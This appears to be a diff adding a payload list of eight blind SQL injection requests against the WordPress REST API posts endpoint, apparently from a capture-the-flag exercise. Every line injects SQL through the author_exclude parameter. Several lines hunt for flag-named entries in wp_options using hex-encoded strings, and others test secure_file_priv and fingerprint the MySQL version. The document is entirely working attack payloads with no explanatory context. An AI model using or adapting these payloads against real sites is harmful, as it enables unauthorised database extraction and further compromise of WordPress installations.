@@ -1,0 +1,8 @@
+ex_flag	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%3D0x666c6167)%3E0--%20-
+ex_flag2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%3D0x464c4147)%3E0--%20-
+like_isctf	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%20LIKE%200x25697363746625)%3E0--%20-
+like_upflag	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%20LIKE%200x255f464c414725)%3E0--%20-
+notping	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%20LIKE%200x25666c616725%20AND%20option_name%3C%3E0x64656661756c745f70696e676261636b5f666c6167)%3E0--%20-
+secfile	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20%40%40secure_file_priv)%20IS%20NULL--%20-
+secfile2	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20%40%40secure_file_priv))%3E%3D0--%20-
+ver	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20%40%40version)%20LIKE%200x3825--%20-
